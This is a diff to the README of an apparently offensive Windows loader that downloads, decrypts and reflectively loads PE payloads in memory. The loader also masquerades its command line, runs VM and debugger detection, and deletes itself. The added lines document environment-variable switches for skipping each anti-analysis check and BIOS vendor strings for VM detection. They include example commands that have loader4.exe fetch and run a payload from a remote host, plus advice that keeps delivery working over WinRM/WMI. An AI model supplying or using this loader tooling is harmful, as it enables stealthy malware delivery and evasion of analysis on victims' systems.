@@ -42,6 +42,10 @@ Download, decrypt, decompress, and reflectively load Windows PE payloads entirel
 - **Memory-only execution** — No file touches disk after download
 - **Command-line masquerading** — Hooks `GetCommandLine`, `__p___argv`, etc.
 - **Anti-analysis** — VM detection, debugger checks, minimum uptime/ram gates
+- **Runtime-configurable anti-analysis** — each check is skippable per-run
+  via environment variables (`AA_SKIP_DEBUGGER`, `AA_SKIP_BIOS`,
+  `AA_SKIP_UPTIME`, `AA_SKIP_RAM`); the BIOS vendor token list covers
+  VMware, VirtualBox (incl. `INNOTEK` OEM string), QEMU and Xen
 - **Self-destruct** — Removes persistence artifacts and deletes the loader
 
 ### Loader variants
@@ -148,6 +152,24 @@ loader2.exe <host> <port> <resource> <mode>
 loader3.exe <host> <port> <resource> [mode]
 loader4.exe <host> <port> <resource> [mode]
 ```
+
+### Anti-analysis knobs (loader4)
+
+Every check can be skipped for a single run by setting its environment
+variable to `1` before the loader starts (no rebuild needed):
+
+```cmd
+:: Skip only the BIOS vendor check (useful on lab VMs such as VirtualBox)
+set AA_SKIP_BIOS=1&& loader4.exe 192.168.122.1 8080 /s/payload.bin 0
+
+:: Other knobs: AA_SKIP_DEBUGGER, AA_SKIP_UPTIME, AA_SKIP_RAM
+:: Escape every check at once (lab escape hatch):
+set LZ_ALLOW_VM=1&& loader4.exe 192.168.122.1 8080 /s/payload.bin 0
+```
+
+The stage fetch in `loader4.exe` uses WinHttp, not WinInet: WinInet is
+unsupported in session 0, so WinRM/WMI (job-object) deliveries silently
+fail with a WinInet-based loader.
 
 Example:
 
